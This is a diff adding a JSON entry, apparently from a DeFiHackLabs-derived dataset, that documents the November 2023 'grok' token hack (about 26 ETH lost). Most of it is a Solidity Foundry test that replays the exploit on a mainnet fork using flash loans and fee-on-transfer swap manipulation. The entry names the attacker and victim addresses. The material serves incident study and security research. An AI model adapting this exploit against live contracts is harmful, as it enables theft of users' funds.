@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20231101_grok",
+  "slug": "grok_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "grok",
+  "attack_date": "2023-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "grok - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~26 ETH\n// Attacker : https://etherscan.io/address/0x864e656c57a5a119f332c47326a35422294db5c9\n// Attack Contract : https://etherscan.io/address/0x03e7b13bcd9b8383f403696c1494845560607eca\n// Vuln Contract : https://etherscan.io/address/0x8390a1DA07E376ef7aDd4Be859BA74Fb83aA02D5\n// Attack Tx : https://explorer.phalcon.xyz/tx/eth/0x3e9bcee951cdad84805e0c82d2a1e982e71f2ec301a1cbd344c832e0acaee813?line=136\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1722841076120130020\n\ncontract ContractTest is Test {\n    Uni_Router_V2 router_v2 = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n    Uni_Router_V3 router_v3 = Uni_Router_V3(0xE592427A0AEce92De3Edee1F18E0157C05861564);\n    IERC20 grok = IERC20(0x8390a1DA07E376ef7aDd4Be859BA74Fb83aA02D5);\n    IERC20 weth = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    Uni_Pair_V3 wethpair = Uni_Pair_V3(0x109830a1AAaD605BbF02a9dFA7B0B92EC2FB7dAa);\n    Uni_Pair_V3 pair = Uni_Pair_V3(0x66bA59cBD09E75B209D1D7E8Cf97f4Ab34DA413B);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 18_538_679 - 1);\n        cheats.label(address(weth), \"WETH\");\n    }\n\n    function testExpolit() public {\n        emit log_named_decimal_uint(\"attaker balance before attack:\", weth.balanceOf(address(this)), weth.decimals());\n        wethpair.flash(address(this), 0, 30_000_000_000_000_000_000, new bytes(1));\n        emit log_named_decimal_uint(\"attaker balance after attack:\", weth.balanceOf(address(this)), weth.decimals());\n    }\n\n    function uniswapV3FlashCallback(uint256 amount0, uint256 amount1, bytes calldata data) external {\n        if (msg.sender == address(wethpair)) {\n            pair.flash(address(this), 63_433_590_767_572_373, 0, new bytes(1));\n            grok.approve(address(router_v3), grok.balanceOf(address(this)));\n            router_v3.exactInputSingle(\n                Uni_Router_V3.ExactInputSingleParams({\n                    tokenIn: address(grok),\n                    tokenOut: address(weth),\n                    fee: 10_000,\n                    recipient: address(this),\n                    deadline: block.timestamp + 100,\n                    amountIn: grok.balanceOf(address(this)),\n                    amountOutMinimum: 30 ether,\n                    sqrtPriceLimitX96: 0\n                })\n            );\n            weth.transfer(address(wethpair), 30 ether + uint256(amount1));\n        } else {\n            weth.approve(address(router_v2), type(uint256).max);\n            grok.approve(address(router_v2), type(uint256).max);\n            grok.approve(address(router_v3), type(uint256).max);\n            //first step\n            address[] memory path = new address[](2);\n            path[0] = address(grok);\n            path[1] = address(weth);\n            router_v2.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                30_695_631_768_482_954, 0, path, address(this), block.timestamp + 100\n            );\n            grok.transfer(address(grok), 2_737_958_999_089_419);\n            router_v2.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                30_000_000_000_000_000, 0, path, address(this), block.timestamp + 100\n            );\n            path[0] = address(weth);\n            path[1] = address(grok);\n            router_v2.swapTokensForExactTokens(\n                64_067_926_675_248_097, weth.balanceOf(address(this)), path, address(this), block.timestamp + 100\n            );\n            grok.transfer(address(pair), grok.balanceOf(address(this)));\n            //second step\n            router_v2.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                30_000_000_000_000_000_000, 0, path, address(this), block.timestamp + 100\n            );\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-11/grok_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1722841076120130020"
+    ]
+  }
+}
